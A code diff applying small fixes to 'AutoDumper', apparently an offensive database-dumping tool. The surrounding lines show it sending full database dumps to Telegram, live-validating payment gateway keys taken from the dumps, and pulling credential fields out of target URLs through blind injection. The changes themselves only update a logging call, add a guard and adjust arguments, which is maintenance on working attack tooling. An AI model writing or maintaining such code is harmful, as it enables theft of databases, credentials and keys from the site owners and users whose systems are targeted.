@@ -28,6 +28,7 @@ import html
 import asyncio
 import aiohttp
 import hashlib
+from urllib.parse import urlparse
 from datetime import datetime
 from typing import Dict, List, Optional, Tuple, Set, Any
 from dataclasses import dataclass, field
@@ -1032,7 +1033,7 @@ class AutoDumper:
                             logger.info(f"[FullDBDump] Sent {filename} to Telegram")
                         else:
                             err = await resp.text()
-                            logger.warn(f"[FullDBDump] Telegram upload failed: {err[:200]}")
+                            logger.warning(f"[FullDBDump] Telegram upload failed: {err[:200]}")
         except Exception as e:
             logger.error(f"[FullDBDump] Upload error: {e}")
 
@@ -1224,6 +1225,9 @@ class AutoDumper:
         """Live-validate keys found in database dumps."""
         try:
             from key_validator import KeyValidator
+            
+            if not self.key_validator:
+                return
             
             keys_to_validate = []
             for key_entry in parsed.gateway_keys:
@@ -2005,7 +2009,7 @@ class AutoDumper:
             for field_name in target_fields:
                 try:
                     value = await scanner.extract_field_blind(
-                        url, best.parameter, field_name, session,
+                        url, best.parameter, session,
                     )
                     if value and len(value) > 2:
                         parsed.credentials.append({
